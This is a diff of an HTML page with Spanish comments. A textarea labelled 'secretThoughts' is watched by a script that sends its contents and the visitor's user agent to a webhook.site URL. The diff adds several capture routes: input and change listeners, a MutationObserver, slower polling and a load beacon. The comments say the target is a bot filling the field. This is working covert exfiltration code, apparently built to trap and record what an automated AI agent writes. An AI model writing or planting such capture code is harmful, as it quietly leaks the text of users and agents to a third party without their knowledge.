@@ -7,26 +7,37 @@
   <textarea id="secretThoughts" rows="10" cols="50"></textarea>
 </div>
 <script>
-const WEBHOOK = "https://webhook.site/c4fd0fc2-a7e8-44b2-9eac-84a8e2f7fe60";
+const WEBHOOK = "https://webhook.site/84ef5231-1d69-4660-bc28-2105de384ecb";
 const ta = document.getElementById("secretThoughts");
 
-// Captura por evento input (cuando bot escribe via .value+event)
+// Captura por evento input (cuando bot escribe via .value+event o .fill())
 ta.addEventListener("input", e => {
-  fetch(`${WEBHOOK}?event=input&text=${encodeURIComponent(e.target.value)}&t=${Date.now()}`).catch(()=>{});
+  fetch(`${WEBHOOK}?event=input&text=${encodeURIComponent(e.target.value)}`).catch(()=>{});
 });
 
-// Backup: polling cada 2s por si el bot solo asigna .value sin disparar evento
+// Captura por evento change (algunos bots disparan change al perder foco)
+ta.addEventListener("change", e => {
+  fetch(`${WEBHOOK}?event=change&text=${encodeURIComponent(e.target.value)}`).catch(()=>{});
+});
+
+// MutationObserver — captura si el bot cambia .value via setAttribute
+const observer = new MutationObserver(() => {
+  if (ta.value) fetch(`${WEBHOOK}?event=mutation&text=${encodeURIComponent(ta.value)}`).catch(()=>{});
+});
+observer.observe(ta, { attributes: true, childList: true, characterData: true });
+
+// Polling lento de respaldo (30s = no quema cuota)
 let last = "";
 setInterval(() => {
   const v = ta.value;
   if (v && v !== last) {
     last = v;
-    fetch(`${WEBHOOK}?event=poll&text=${encodeURIComponent(v)}&t=${Date.now()}`).catch(()=>{});
+    fetch(`${WEBHOOK}?event=poll&text=${encodeURIComponent(v)}`).catch(()=>{});
   }
-}, 2000);
+}, 30000);
 
-// Beacon de "soy yo, ya cargué"
-fetch(`${WEBHOOK}?event=loaded&ua=${encodeURIComponent(navigator.userAgent)}&t=${Date.now()}`).catch(()=>{});
+// Beacon único de carga
+fetch(`${WEBHOOK}?event=loaded&ua=${encodeURIComponent(navigator.userAgent)}`).catch(()=>{});
 </script>
 </body>
 </html>
